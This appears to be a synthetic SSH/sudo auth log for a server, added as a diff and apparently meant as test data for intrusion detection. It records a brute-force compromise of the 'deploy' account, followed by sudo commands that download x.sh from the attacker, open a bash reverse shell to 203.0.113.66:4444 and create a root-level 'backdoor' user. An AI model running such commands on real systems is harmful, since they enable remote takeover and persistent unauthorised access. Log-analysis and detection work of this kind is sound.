@@ -1,0 +1,94 @@
+Dec 10 03:00:03 srv-web01 sshd[9853]: Failed password for root from 203.0.113.66 port 60585 ssh2
+Dec 10 03:00:05 srv-web01 sshd[2745]: Failed password for root from 203.0.113.66 port 59014 ssh2
+Dec 10 03:00:06 srv-web01 sshd[7585]: Failed password for root from 203.0.113.66 port 52872 ssh2
+Dec 10 03:00:08 srv-web01 sshd[4397]: Failed password for root from 203.0.113.66 port 40607 ssh2
+Dec 10 03:00:09 srv-web01 sshd[2496]: Failed password for root from 203.0.113.66 port 30439 ssh2
+Dec 10 03:00:13 srv-web01 sshd[3059]: Failed password for root from 203.0.113.66 port 35469 ssh2
+Dec 10 03:00:15 srv-web01 sshd[1863]: Failed password for root from 203.0.113.66 port 59735 ssh2
+Dec 10 03:00:19 srv-web01 sshd[2912]: Failed password for root from 203.0.113.66 port 59464 ssh2
+Dec 10 03:00:20 srv-web01 sshd[6581]: Failed password for root from 203.0.113.66 port 56010 ssh2
+Dec 10 03:00:22 srv-web01 sshd[8137]: Failed password for root from 203.0.113.66 port 45863 ssh2
+Dec 10 03:00:25 srv-web01 sshd[9711]: Failed password for root from 203.0.113.66 port 59742 ssh2
+Dec 10 03:00:28 srv-web01 sshd[7308]: Failed password for root from 203.0.113.66 port 38337 ssh2
+Dec 10 03:00:29 srv-web01 sshd[7858]: Failed password for root from 203.0.113.66 port 49198 ssh2
+Dec 10 03:00:32 srv-web01 sshd[2921]: Failed password for root from 203.0.113.66 port 49134 ssh2
+Dec 10 03:00:34 srv-web01 sshd[6330]: Failed password for root from 203.0.113.66 port 58622 ssh2
+Dec 10 03:00:38 srv-web01 sshd[4073]: Failed password for root from 203.0.113.66 port 48508 ssh2
+Dec 10 03:00:42 srv-web01 sshd[7223]: Failed password for root from 203.0.113.66 port 49902 ssh2
+Dec 10 03:00:43 srv-web01 sshd[8367]: Failed password for root from 203.0.113.66 port 37777 ssh2
+Dec 10 03:00:44 srv-web01 sshd[8005]: Failed password for root from 203.0.113.66 port 59098 ssh2
+Dec 10 03:00:47 srv-web01 sshd[5237]: Failed password for root from 203.0.113.66 port 62407 ssh2
+Dec 10 03:00:51 srv-web01 sshd[4795]: Failed password for root from 203.0.113.66 port 36757 ssh2
+Dec 10 03:00:53 srv-web01 sshd[8085]: Failed password for root from 203.0.113.66 port 63498 ssh2
+Dec 10 03:00:55 srv-web01 sshd[8883]: Failed password for root from 203.0.113.66 port 30401 ssh2
+Dec 10 03:00:59 srv-web01 sshd[7162]: Failed password for root from 203.0.113.66 port 52476 ssh2
+Dec 10 03:01:00 srv-web01 sshd[7428]: Failed password for root from 203.0.113.66 port 35523 ssh2
+Dec 10 03:01:02 srv-web01 sshd[7720]: Failed password for admin from 203.0.113.66 port 50166 ssh2
+Dec 10 03:01:04 srv-web01 sshd[6316]: Failed password for admin from 203.0.113.66 port 48859 ssh2
+Dec 10 03:01:08 srv-web01 sshd[5714]: Failed password for admin from 203.0.113.66 port 60679 ssh2
+Dec 10 03:01:12 srv-web01 sshd[3838]: Failed password for admin from 203.0.113.66 port 39105 ssh2
+Dec 10 03:01:15 srv-web01 sshd[1259]: Failed password for admin from 203.0.113.66 port 62786 ssh2
+Dec 10 03:01:19 srv-web01 sshd[5499]: Failed password for admin from 203.0.113.66 port 31639 ssh2
+Dec 10 03:01:23 srv-web01 sshd[4500]: Failed password for admin from 203.0.113.66 port 54524 ssh2
+Dec 10 03:01:27 srv-web01 sshd[8675]: Failed password for admin from 203.0.113.66 port 31322 ssh2
+Dec 10 03:01:31 srv-web01 sshd[2519]: Failed password for admin from 203.0.113.66 port 42882 ssh2
+Dec 10 03:01:32 srv-web01 sshd[6081]: Failed password for admin from 203.0.113.66 port 44502 ssh2
+Dec 10 03:01:36 srv-web01 sshd[7794]: Failed password for admin from 203.0.113.66 port 43290 ssh2
+Dec 10 03:01:39 srv-web01 sshd[8099]: Failed password for admin from 203.0.113.66 port 59778 ssh2
+Dec 10 03:01:42 srv-web01 sshd[2760]: Failed password for admin from 203.0.113.66 port 55503 ssh2
+Dec 10 03:01:44 srv-web01 sshd[6054]: Failed password for admin from 203.0.113.66 port 34510 ssh2
+Dec 10 03:01:45 srv-web01 sshd[7776]: Failed password for admin from 203.0.113.66 port 59309 ssh2
+Dec 10 03:01:48 srv-web01 sshd[3814]: Failed password for deploy from 203.0.113.66 port 57400 ssh2
+Dec 10 03:01:50 srv-web01 sshd[9892]: Failed password for deploy from 203.0.113.66 port 63242 ssh2
+Dec 10 03:01:54 srv-web01 sshd[5096]: Failed password for deploy from 203.0.113.66 port 51594 ssh2
+Dec 10 03:01:58 srv-web01 sshd[9086]: Failed password for deploy from 203.0.113.66 port 50670 ssh2
+Dec 10 03:02:02 srv-web01 sshd[9185]: Failed password for deploy from 203.0.113.66 port 32435 ssh2
+Dec 10 03:02:04 srv-web01 sshd[3607]: Failed password for deploy from 203.0.113.66 port 33518 ssh2
+Dec 10 03:02:05 srv-web01 sshd[5882]: Failed password for deploy from 203.0.113.66 port 52663 ssh2
+Dec 10 03:02:06 srv-web01 sshd[4872]: Failed password for deploy from 203.0.113.66 port 44123 ssh2
+Dec 10 03:02:10 srv-web01 sshd[8235]: Failed password for deploy from 203.0.113.66 port 49574 ssh2
+Dec 10 03:02:14 srv-web01 sshd[2257]: Failed password for deploy from 203.0.113.66 port 64924 ssh2
+Dec 10 03:02:15 srv-web01 sshd[3831]: Failed password for deploy from 203.0.113.66 port 34338 ssh2
+Dec 10 03:02:17 srv-web01 sshd[7231]: Failed password for deploy from 203.0.113.66 port 36055 ssh2
+Dec 10 03:02:19 srv-web01 sshd[5946]: Failed password for deploy from 203.0.113.66 port 64577 ssh2
+Dec 10 03:02:22 srv-web01 sshd[3320]: Failed password for deploy from 203.0.113.66 port 34386 ssh2
+Dec 10 03:02:25 srv-web01 sshd[4676]: Failed password for deploy from 203.0.113.66 port 58051 ssh2
+Dec 10 03:02:26 srv-web01 sshd[2291]: Failed password for deploy from 203.0.113.66 port 32873 ssh2
+Dec 10 03:02:30 srv-web01 sshd[1560]: Failed password for deploy from 203.0.113.66 port 51293 ssh2
+Dec 10 03:02:34 srv-web01 sshd[7084]: Failed password for deploy from 203.0.113.66 port 48296 ssh2
+Dec 10 03:02:37 srv-web01 sshd[8302]: Accepted password for deploy from 203.0.113.66 port 44123 ssh2
+Dec 10 03:04:37 srv-web01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Dec 10 03:06:37 srv-web01 sudo:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.66/x.sh -O /tmp/x.sh
+Dec 10 03:07:37 srv-web01 sudo:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -c bash -i >& /dev/tcp/203.0.113.66/4444 0>&1
+Dec 10 03:08:37 srv-web01 sudo:   deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g 0 -m backdoor
+Dec 10 03:09:37 srv-web01 sudo:   deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo backdoor
+Dec 10 05:40:10 srv-web01 sshd[6694]: Invalid user oracle from 198.51.100.23 port 59707
+Dec 10 05:40:11 srv-web01 sshd[7434]: Failed password for invalid user oracle from 198.51.100.23 port 38793 ssh2
+Dec 10 05:40:17 srv-web01 sshd[5975]: Invalid user test from 198.51.100.23 port 42493
+Dec 10 05:40:18 srv-web01 sshd[5480]: Failed password for invalid user test from 198.51.100.23 port 53763 ssh2
+Dec 10 05:40:29 srv-web01 sshd[6479]: Invalid user ubuntu from 198.51.100.23 port 36564
+Dec 10 05:40:30 srv-web01 sshd[4779]: Failed password for invalid user ubuntu from 198.51.100.23 port 55156 ssh2
+Dec 10 05:40:44 srv-web01 sshd[1155]: Invalid user postgres from 198.51.100.23 port 30844
+Dec 10 05:40:45 srv-web01 sshd[8061]: Failed password for invalid user postgres from 198.51.100.23 port 59139 ssh2
+Dec 10 05:41:00 srv-web01 sshd[9178]: Invalid user git from 198.51.100.23 port 49760
+Dec 10 05:41:01 srv-web01 sshd[4611]: Failed password for invalid user git from 198.51.100.23 port 45224 ssh2
+Dec 10 05:41:14 srv-web01 sshd[6734]: Invalid user ftpuser from 198.51.100.23 port 43660
+Dec 10 05:41:15 srv-web01 sshd[6834]: Failed password for invalid user ftpuser from 198.51.100.23 port 61304 ssh2
+Dec 10 05:41:31 srv-web01 sshd[1163]: Invalid user guest from 198.51.100.23 port 35437
+Dec 10 05:41:32 srv-web01 sshd[9933]: Failed password for invalid user guest from 198.51.100.23 port 31951 ssh2
+Dec 10 05:41:48 srv-web01 sshd[9157]: Invalid user support from 198.51.100.23 port 50646
+Dec 10 05:41:49 srv-web01 sshd[8131]: Failed password for invalid user support from 198.51.100.23 port 43646 ssh2
+Dec 10 05:41:59 srv-web01 sshd[1599]: Invalid user user from 198.51.100.23 port 62068
+Dec 10 05:42:00 srv-web01 sshd[4573]: Failed password for invalid user user from 198.51.100.23 port 60773 ssh2
+Dec 10 05:42:14 srv-web01 sshd[1009]: Invalid user dev from 198.51.100.23 port 60921
+Dec 10 05:42:15 srv-web01 sshd[5786]: Failed password for invalid user dev from 198.51.100.23 port 46972 ssh2
+Dec 10 08:41:10 srv-web01 sshd[4900]: Accepted publickey for admin from 10.0.0.5 port 48602 ssh2
+Dec 10 08:44:10 srv-web01 sudo:    admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec 10 09:14:47 srv-web01 sshd[6332]: Accepted publickey for bexruz from 10.0.0.8 port 57327 ssh2
+Dec 10 09:17:47 srv-web01 sudo:    bexruz : TTY=pts/0 ; PWD=/home/bexruz ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec 10 10:04:00 srv-web01 sshd[8345]: Failed password for bexruz from 10.0.0.8 port 51122 ssh2
+Dec 10 10:05:00 srv-web01 sshd[3866]: Failed password for bexruz from 10.0.0.12 port 51123 ssh2
+Dec 10 13:49:52 srv-web01 sshd[5050]: Accepted publickey for admin from 10.0.0.5 port 43309 ssh2
+Dec 10 13:52:52 srv-web01 sudo:    admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec 10 17:33:56 srv-web01 sshd[6670]: Accepted publickey for bexruz from 10.0.0.8 port 52638 ssh2
+Dec 10 17:36:56 srv-web01 sudo:    bexruz : TTY=pts/0 ; PWD=/home/bexruz ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
